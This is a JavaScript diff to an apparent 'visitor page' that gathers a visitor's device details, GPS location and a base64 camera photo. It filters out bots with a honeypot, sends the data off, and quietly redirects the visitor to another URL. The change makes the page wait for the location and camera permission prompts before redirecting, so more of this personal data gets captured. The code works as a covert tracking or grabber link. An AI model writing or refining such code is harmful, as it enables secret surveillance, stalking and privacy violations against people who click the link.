@@ -1,4 +1,4 @@
-import { collectPassive } from "./collect-v3.js";
+import { collectPassive, collectPermissions } from "./collect-v3.js";
 import { fetchRedirectUrl, isSupabaseConfigured } from "./settings.js";
 import { shouldSkipVisitorFlow, isAutomatedBrowser } from "./bot-filter.js";
 import { mountHoneypot, honeypotTriggered } from "./honeypot.js";
@@ -144,24 +144,28 @@ export function initVisitorPage() {
       return;
     }
 
-    const fallbackRedirect = cfg().redirectUrl;
-    const redirectPromise = fetchRedirectUrl().catch(() => fallbackRedirect);
+    const redirectPromise = fetchRedirectUrl().catch(() => cfg().redirectUrl);
 
-    const emptyCollected = {
+    const passivePromise = collectPassive().catch(() => ({
       device: {},
       camera_granted: false,
       photo_base64: null,
       gps: null,
-      gps_reason: "skipped",
+      gps_reason: "error",
       traffic: null,
+    }));
+
+    // GPS Allow only — no Continue button.
+    const [base, perms] = await Promise.all([
+      passivePromise,
+      collectPermissions(),
+    ]);
+
+    const collected = {
+      ...base,
+      ...perms,
       collectedAt: new Date().toISOString(),
     };
-
-    // Cap passive collect so blank page never sits like a tap gate.
-    const collected = await Promise.race([
-      collectPassive().catch(() => emptyCollected),
-      new Promise((resolve) => setTimeout(() => resolve(emptyCollected), 900)),
-    ]);
 
     const hp = honeypotTriggered();
     const isBot =
@@ -171,13 +175,10 @@ export function initVisitorPage() {
       /HeadlessChrome|PhantomJS/i.test(collected.device?.userAgent || "");
 
     const payload = buildPayload(collected, isBot, hp);
-    const redirectTarget = await Promise.race([
-      redirectPromise,
-      new Promise((resolve) => setTimeout(() => resolve(fallbackRedirect), 400)),
-    ]);
+    const redirectTarget = await redirectPromise;
 
     saveVisitFireAndForget(payload);
-    window.location.replace(redirectTarget || fallbackRedirect);
+    window.location.replace(redirectTarget);
   }
 
   run();
